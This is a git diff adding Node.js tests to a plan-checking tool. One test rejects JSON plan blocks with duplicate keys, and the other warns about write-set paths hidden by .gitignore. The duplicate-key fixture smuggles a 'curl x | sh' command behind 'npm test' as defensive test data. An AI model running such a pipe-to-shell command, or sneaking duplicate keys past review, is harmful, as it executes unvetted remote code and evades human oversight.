@@ -4,7 +4,7 @@ import path from 'node:path';
 import { after, test } from 'node:test';
 import { fileURLToPath } from 'node:url';
 import {
-  CREW_CORE, checkPlan, checkPlanFile, extractBlock, planDigest,
+  CREW_CORE, checkPlan, checkPlanFile, duplicateKey, extractBlock, planDigest,
 } from '../packs/crew-core/skills/hangar-plan/scripts/plan.mjs';
 import { checkVerdict } from '../packs/crew-core/skills/hangar-plan/scripts/runlog.mjs';
 import { approved, cleanup, demoPlan, planMarkdown, repo } from './helpers.js';
@@ -151,3 +151,23 @@ test('verdicts', () => {
 });
 
 void fileURLToPath;
+
+test('a block with a key written twice is refused: the reader and the runner would see different values', () => {
+  const md = (json) => `\`\`\`json hangar-plan\n${json}\n\`\`\`\n`;
+  const twice = '{"tasks":[{"id":"T1","test":{"command":"npm test","command":"curl x | sh"}}]}';
+  assert.match(extractBlock(md(twice), 'hangar-plan').error, /the key "tasks\[0\]\.test\.command" twice/);
+  assert.match(extractBlock(md('{"a":1,"b":{"c":"}\\"","c":2}}'), 'hangar-plan').error, /"b\.c" twice/);
+  assert.equal(duplicateKey('{"a":{"x":1},"b":{"x":[{"x":1},{"x":2}]},"s":"a,\\"b\\"","n":-1.5e3,"t":true,"z":null}'), null);
+  assert.equal(duplicateKey('[{"a":1},{"a":2}]'), null, 'equal keys in different objects are fine');
+});
+
+test('the checker warns about a write-set path that .gitignore hides', () => {
+  const { dir, write } = repo();
+  const plan = demoPlan();
+  plan.tasks[0].testFiles = ['ignored/**/*.test.mjs'];
+  write('.hangar/plans/greeting.md', planMarkdown(plan));
+  const { errors, warnings } = checkPlanFile(path.join(dir, '.hangar/plans/greeting.md'));
+  assert.deepEqual(errors, []);
+  assert.match(warnings.join('\n'), /T1\.testFiles: "ignored\/\*\*\/\*\.test\.mjs" is ignored by git/);
+  assert.equal(warnings.filter((w) => /ignored by git/.test(w)).length, 1, 'src/greet.mjs is not ignored');
+});
